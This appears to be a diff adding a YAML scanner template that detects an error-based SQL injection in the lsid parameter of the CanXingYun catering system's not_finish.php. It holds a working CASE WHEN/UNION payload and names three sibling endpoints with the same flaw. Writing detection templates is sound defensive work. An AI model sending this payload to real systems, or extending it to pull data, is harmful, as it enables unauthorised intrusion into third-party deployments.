@@ -1,0 +1,63 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-cyx-notfinish-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/logistics/home_warning/php/not_finish.php?do=getList&lsid=(SELECT+(CASE+WHEN+(6192=6193)+THEN+%27%27+ELSE+(SELECT+9641+UNION+SELECT+2384)+END))'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: lsid 参数条件恒假触发子查询返回多行错误，回显 SQL 错误特征
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: Subquery returns more than 1 row
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: 喰星云
+Lang: [php]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 喰星云数字化餐饮服务系统 not_finish.php SQL 注入（报错回显验证）
+    Description: |
+      喰星云数字化餐饮服务系统 /logistics/home_warning/php/not_finish.php 的 lsid 参数
+      未做参数化处理，可注入子查询；MySQL 报错信息直接回显到响应。
+      判定依据（报错特征回显）：payload 构造条件恒假的 CASE WHEN 使 (SELECT 9641 UNION SELECT
+      2384) 必然执行并触发 Subquery returns more than 1 row 错误，只有响应包含该错误串才判定
+      漏洞，误报率低。
+      已知边界：需 MySQL 且未关闭报错回显；同系统 shelflife.php/stock.php/not_out_depot.php
+      存在同类问题，本模板只覆盖 not_finish.php 端点。
+    Solution: |
+      对 lsid 参数使用预编译参数化查询；关闭详细 SQL 错误回显。
+  en:
+    Name: CanXingYun Catering System not_finish.php SQL Injection (Error Echo Verify)
+    Description: |
+      The lsid parameter of CanXingYun /logistics/home_warning/php/not_finish.php is not
+      parameterized and MySQL errors are echoed to the response.
+      Detection (error signature): the payload uses an always-false CASE WHEN so (SELECT 9641 UNION
+      SELECT 2384) always runs and raises "Subquery returns more than 1 row"; a hit requires that
+      error string in the response.
+      Known limits: requires MySQL with error display on; sibling endpoints (shelflife.php,
+      stock.php, not_out_depot.php) share the flaw but are not covered by this template.
+    Solution: |
+      Parameterize lsid; disable verbose SQL error output.
